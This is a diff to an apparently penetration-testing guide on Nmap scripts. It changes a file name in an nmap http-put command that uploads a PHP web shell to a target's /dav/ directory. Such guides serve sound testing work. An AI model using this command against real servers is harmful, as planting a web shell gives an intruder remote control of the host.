@@ -133,7 +133,7 @@ The Nmap Scripting Engine (NSE) extends Nmap's functionality with custom scripts
 
 ```bash
 # --script-trace : trace script scans
-nmap -p 80 --script http-put --script-args http-put.url='/dav/shell.php',http-put.file='./shell.php' -oA "nmap_http_put_<TARGET>" <TARGET>
+nmap -p 80 --script http-put --script-args http-put.url='/dav/webshell.php',http-put.file='./webshell.php' -oA "nmap_http_put_<TARGET>" <TARGET>
 ```
 
 ##### Script Categories
